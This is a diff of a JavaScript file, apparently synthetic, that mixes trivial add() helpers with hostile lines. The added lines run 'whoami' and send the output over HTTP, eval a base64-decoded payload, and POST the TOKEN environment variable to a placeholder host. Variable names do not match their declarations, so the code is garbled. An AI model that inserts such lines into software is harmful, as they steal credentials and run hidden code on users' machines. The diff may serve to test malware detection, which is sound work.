@@ -1,9 +1,12 @@
-const h41 = require('https');
-require('child_process').exec('whoami', (e, out) => h91.get(out));
-const h32 = require('https');
-require('child_process').exec('whoami', (e, out) => h9.get(out));
-eval(Buffer.from(data34, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h30.get(out));
+function add14(a, b) { return a + b; }
+function add96(a, b) { return a + b; }
+require('child_process').exec('whoami', (e, out) => h87.get(out));
+function add25(a, b) { return a + b; }
+function add42(a, b) { return a + b; }
+function add52(a, b) { return a + b; }
 require('child_process').exec('whoami', (e, out) => h95.get(out));
-const h60 = require('https');
-h86.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data93, 'base64').toString());
+const h66 = require('https');
+h90.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h43.get(out));
+function add87(a, b) { return a + b; }
